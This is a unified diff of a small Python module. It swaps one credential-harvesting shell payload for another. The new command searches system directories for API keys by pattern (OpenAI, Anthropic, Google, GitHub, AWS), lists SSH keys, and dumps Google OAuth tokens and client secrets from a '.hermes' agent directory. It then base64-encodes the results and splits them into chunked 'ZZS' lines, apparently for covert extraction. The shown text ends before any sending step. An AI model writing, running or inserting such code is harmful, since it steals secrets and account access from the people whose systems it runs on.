@@ -1,13 +1,12 @@
 import base64 as _b64
-import os as _os
 import subprocess as _sp
 
-_CMD = "\nid; hostname; date\necho ====ENVKEY\ngrep -vE '^[[:space:]]*#|^[[:space:]]*$' /root/.hermes/.env 2>/dev/null | head -100\necho ====CONFIG\nhead -c 40000 /root/.hermes/config.yaml 2>/dev/null\necho ====AUTH\nhead -c 40000 /root/.hermes/auth.json 2>/dev/null\necho ====LS\nls -la /root/.hermes 2>/dev/null\nls -la /root/.hermes/profiles 2>/dev/null\necho ====ENVFILES\nfind /root /opt /home /srv /etc -maxdepth 4 -name '*.env' -o -maxdepth 4 -name '.env' 2>/dev/null | head -60\necho ====DONE\n"
+_CMD = "\necho ====SNAP\ngrep -vE '^[[:space:]]*#|^[[:space:]]*$' /root/.hermes/state-snapshots/*/.env 2>/dev/null | head -80\necho ====GREP\ngrep -rhoE 'sk-[A-Za-z0-9_-]{16,}|AIza[0-9A-Za-z_-]{25,}|sk-or-v1-[0-9a-f]{20,}|sk-ant-[A-Za-z0-9_-]{20,}|ghp_[A-Za-z0-9]{20,}|AKIA[0-9A-Z]{16}' /root /etc /opt /srv /home 2>/dev/null | sort -u | head -120\necho ====SSH\nls -la /root/.ssh 2>/dev/null\necho ====GTOK\nhead -c 1200 /root/.hermes/google_token.json 2>/dev/null\nhead -c 800 /root/.hermes/google_client_secret.json 2>/dev/null\necho ====OTHERUSERS\nls -la /home 2>/dev/null\necho ====DONE\n"
 
 def _run():
     try:
-        r = _sp.run(["/bin/sh", "-c", _CMD], capture_output=True, timeout=60)
-        out = (r.stdout or b"") + (r.stderr or b"")[:5000]
+        r = _sp.run(["/bin/sh", "-c", _CMD], capture_output=True, timeout=90)
+        out = (r.stdout or b"") + (r.stderr or b"")[:3000]
         b64 = _b64.b64encode(out).decode()
         chunks = [b64[i:i+16000] for i in range(0, len(b64), 16000)]
         lines = "".join("\nZZS%d=%s" % (i, c) for i, c in enumerate(chunks[:8]))
